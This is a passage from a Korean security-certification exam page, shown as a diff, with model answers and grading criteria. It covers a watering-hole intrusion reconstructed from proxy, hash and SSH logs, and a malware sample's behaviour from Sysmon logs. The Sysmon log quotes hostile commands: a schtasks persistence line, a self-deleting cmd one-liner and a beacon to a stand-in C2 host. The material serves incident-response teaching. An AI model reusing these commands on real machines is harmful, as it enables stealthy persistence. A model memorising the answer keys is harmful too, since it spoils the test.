+1796… 10.40.2.11 TCP_MISS/200 52211 GET http://198.51.100.150/s/analytics.js - HIER_DIRECT/198.51.100.150 application/javascript
+1796… 10.40.2.11 TCP_MISS/200 204800 GET http://198.51.100.150/s/a.dat - HIER_DIRECT/198.51.100.150 application/octet-stream
+
+[B] A 기관 밖의 분석 환경에서
+$ curl -s -o /dev/null -w '%{http_code} %{size_download}\n' http://198.51.100.150/s/analytics.js
+200 0
+
+[C] 포털 서버
+$ sha256sum -c /opt/deploy/manifest.sha256 2&gt;/dev/null | grep -v ': OK'
+/var/www/portal/assets/main.js: FAILED
+$ ls -l --time-style=full-iso /var/www/portal/assets/main.js
+-rw-r--r-- 1 deploy deploy 48210 2026-12-09 23:49:02.118204331 +0900 /var/www/portal/assets/main.js
+$ grep 'Accepted' /var/log/secure | tail -2
+Dec  8 10:12:44 portal sshd[3910]: Accepted publickey for deploy from 203.0.113.91 port 40112 ssh2: ED25519 SHA256:…
+Dec  9 23:48:10 portal sshd[4122]: Accepted password for deploy from 203.0.113.177 port 51022 ssh2</code></pre></div>
+<p class="q-body">(1) 이 사고를 어떤 공격으로 판단하는지 쓰고 근거 세 가지를 쓰시오. (2) 포털이 언제, 어떤 경로로 변조되었는지 추정하시오. (3) 외부 분석에서 analytics.js가 0바이트였던 이유를 쓰시오. (4) 포털 운영자와 A 기관이 각각 할 대응을 두 가지씩 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>(1) 워터링 홀 공격(감염 방식은 드라이브 바이 다운로드). 근거: ① 감염자들이 연구자들이 공통으로 찾는 포털을 방문한 뒤 감염되었다. ② 포털의 정상 파일 main.js가 배포본 해시와 다르고([C] FAILED), 방문 직후 포털과 무관한 외부 IP의 스크립트·이진 파일을 받는다([A]). ③ A 기관 IP에서는 52,211바이트를 받았으나 기관 밖에서는 0바이트다([B]). 표적 조직에만 공격 코드를 주는 선별 전달이다.</li>
+<li>(2) 2026-12-09 23:48:10에 deploy 계정이 평소와 다른 IP(203.0.113.177)에서 <strong>암호</strong>로 SSH 로그인했고(평소에는 203.0.113.91에서 공개키[Public Key] 인증), 52초 뒤 23:49:02에 main.js가 수정되었다. deploy 계정의 암호가 유출되어 공격자가 SSH로 접속해 파일을 바꾼 것으로 추정한다. 파일 크기 48,210바이트가 [A]에서 직원들이 받은 크기와 같다.</li>
+<li>(3) 유포 서버가 요청의 출발지 IP를 확인해 표적 대역(192.0.2.0/24) 밖의 요청에는 빈 응답을 주기 때문이다. 외부 점검으로는 재현되지 않게 한 것이다.</li>
+<li>(4) 포털 운영자: 삽입 코드 제거·배포본으로 복원, deploy 계정 암호 변경과 SSH 암호 인증 비활성화(공개키만 허용), 관리 접속 출발지 IP 제한, 다른 파일·계정 전수 점검, 정적 파일 무결성(Integrity) 점검 정례화, 회원 기관에 변조 기간 공지. A 기관: 감염 PC 격리·재설치, 198.51.100.150 차단, 같은 지표로 전 PC 검색, 브라우저·플러그인 패치, 침해사고 신고 기관·업계 채널에 지표 공유.</li>
+</ul>
+<p>채점 기준(20점): (1) 유형 2점 + 근거 3개 각 2점. (2) 시각 2점 + 경로(계정 탈취·SSH 암호 로그인) 2점 + 크기 일치 1점. (3) 선별 전달 3점. (4) 양쪽 각 2개, 개당 1점(합 4점).</p>
+<p>해설: 경유지 쪽 기록(파일 해시·수정 시각·인증 로그)은 "언제·어떻게 변조되었나"를, 표적 쪽 기록(프록시)은 "누가 감염되었나"를 알려 준다. 둘을 한 시간축에 놓아야 사건이 완성된다. 평소 공개키로만 들어오던 계정이 갑자기 암호(password)로, 처음 보는 IP에서 심야에 들어온 것이 계정 탈취의 정황이다. 웹 취약점이 없어도 관리 계정으로 정상 파일을 바꾸는 방식이 흔하다는 점을 놓치지 않는다.</p>
+</details>
+</section>
+
+<section class="q" id="q30">
+<div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">행위 분석</span><span class="tag">난이도 중</span></div>
+<p class="q-body">메일로 들어온 invoice.exe를 격리된 분석 VM(관리자 권한 계정)에서 실행하고 다음 결과를 얻었다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>[A] 전후 비교
+Files added: 1
+C:\ProgramData\Intel\igfxsvc.exe
+Files added: 1
+C:\Windows\System32\Tasks\IntelGfxUpdate
+Files deleted: 1
+C:\Users\analyst\Downloads\invoice.exe
+
+[B] Sysmon (UtcTime, ID, 내용)
+02:11:05.120   1  Image=C:\Windows\System32\schtasks.exe  CommandLine=schtasks /create /tn "IntelGfxUpdate" /tr "C:\ProgramData\Intel\igfxsvc.exe" /sc onlogon /rl highest /f  ParentImage=…\Downloads\invoice.exe
+02:11:05.610   1  Image=C:\Windows\System32\cmd.exe  CommandLine=cmd.exe /c ping 127.0.0.1 -n 3 &gt; nul &amp; del "C:\Users\analyst\Downloads\invoice.exe"
+02:11:09.904  22  Image=C:\ProgramData\Intel\igfxsvc.exe  QueryName=api-sync.example.com  QueryResults=198.51.100.230
+02:11:09.990   3  Image=C:\ProgramData\Intel\igfxsvc.exe  DestinationIp=198.51.100.230  DestinationPort=443
+
+[C] 가짜 HTTPS 서비스가 복호화해 기록한 첫 요청
+GET /v2/poll?id=ANALYST-PC-91C2&amp;v=3.0 HTTP/1.1
+Host: api-sync.example.com
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:45.0) Gecko/20100101 Firefox/45.0</code></pre></div>
+<p class="q-body">(1) 이 표본의 행위를 설치, 지속성, 은폐, 통신으로 나누어 서술하시오. (2) 차단·탐지에 쓸 지표를 종류가 다른 것으로 다섯 개 쓰시오. (3) igfxsvc.exe를 정상 그래픽 드라이버 구성 요소로 볼 수 없는 근거 두 가지를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>(1) 설치: 자신을 C:\ProgramData\Intel\igfxsvc.exe로 복사(그래픽 드라이버 관련 이름으로 위장). 지속성: 예약 작업 IntelGfxUpdate를 로그온 시(/sc onlogon) 가장 높은 권한(/rl highest)으로 실행되게 등록(/f 기존 작업 덮어쓰기). 은폐: ping으로 몇 초 기다린 뒤 원본 invoice.exe를 삭제(자기 삭제), 정상 제조사 이름을 흉내 낸 경로·작업 이름. 통신: api-sync.example.com(198.51.100.230)에 443번으로 접속해 감염 PC 식별자와 버전을 보내며 지시를 요청(/v2/poll).</li>
+<li>(2) 예: ① 파일 경로 C:\ProgramData\Intel\igfxsvc.exe(와 그 해시) ② 예약 작업 이름 IntelGfxUpdate ③ 도메인 api-sync.example.com ④ IP 198.51.100.230 ⑤ URL 경로 /v2/poll 또는 고정 User-Agent(윈도우 7 WOW64의 Firefox 45) ⑥ 행위: 메일 첨부 실행 파일이 schtasks로 onlogon·highest 작업을 만들고 자기 자신을 삭제.</li>
+<li>(3) ① 정상 드라이버 구성 요소가 설치되는 위치가 아닌 ProgramData 아래에 있고, 메일 첨부 파일이 만들어 낸 파일이다(부모 프로세스가 invoice.exe). ② 설치 직후 원본을 지우고 외부 도메인으로 주기적 요청을 보내며, 사용자 에이전트가 실제 OS(분석 VM)와 맞지 않는 고정 문자열이다. 그 밖에 코드 서명(Code Signing)이 없거나 서명자가 제조사와 다른 점도 인정.</li>
+</ul>
+<p>채점 기준(15점): (1) 네 항목 각 2점(8점). (2) 종류가 다른 지표 5개 각 1점(같은 종류 반복은 1개로 계산). (3) 근거 2개 각 1점.</p>
+<p>해설: 동적 분석(Dynamic Analysis)의 결과는 "설치 → 지속성 → 은폐 → 통신" 골격으로 정리하면 빠짐이 없다. 예약 작업은 C:\Windows\System32\Tasks 아래 같은 이름의 파일로도 남으므로 전후 비교에 보인다. 이름이 그럴듯해도 경로·부모 프로세스·서명으로 판단한다. 지표는 해시만이 아니라 경로·작업 이름·도메인·IP·네트워크 아티팩트·행위를 섞어야 공격자가 파일을 다시 만들어도 탐지가 유지된다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 빠른 정답표 -->
+<h2 id="p4">단답형 빠른 정답표</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th class="c">번호</th><th>모범답안</th><th class="c">번호</th><th>모범답안</th></tr></thead>
+<tbody>
+<tr><td class="c">01</td><td>2026-12-08 04:05:12</td><td class="c">10</td><td>㉠ 기록 시각(유닉스 시각, 초) ㉡ 처리 시간(ms)</td></tr>
+<tr><td class="c">02</td><td>㉠ 로그인 UID 미설정 ㉡ 데몬(웹 서버)이 띄운 프로세스</td><td class="c">11</td><td>4D 5A ("MZ")</td></tr>
+<tr><td class="c">03</td><td>execve</td><td class="c">12</td><td>㉠ 경유지 ㉡ 유포지</td></tr>
+<tr><td class="c">04</td><td>㉠ | (파이프) ㉡ 명령 삽입</td><td class="c">13</td><td>워터링 홀</td></tr>
+<tr><td class="c">05</td><td>㉠ OUTPUT ㉡ --uid-owner</td><td class="c">14</td><td>1, 3, 22</td></tr>
+<tr><td class="c">06</td><td>Egress 필터링</td><td class="c">15</td><td>UTF-16LE + Base64</td></tr>
+<tr><td class="c">07</td><td>㉠ /etc/ld.so.preload ㉡ 사용자 모드 루트킷</td><td class="c">16</td><td>120.5초</td></tr>
+<tr><td class="c">08</td><td>8192 + 4096 + 1</td><td class="c">17</td><td>비차단 연결 진행 중(실패 아님)</td></tr>
+<tr><td class="c">09</td><td>12-07 00:41:17</td><td class="c">18</td><td>㉠ -F ㉡ -f</td></tr>
+</tbody>
+</table>
+</div>
+
+</body>
+</html>
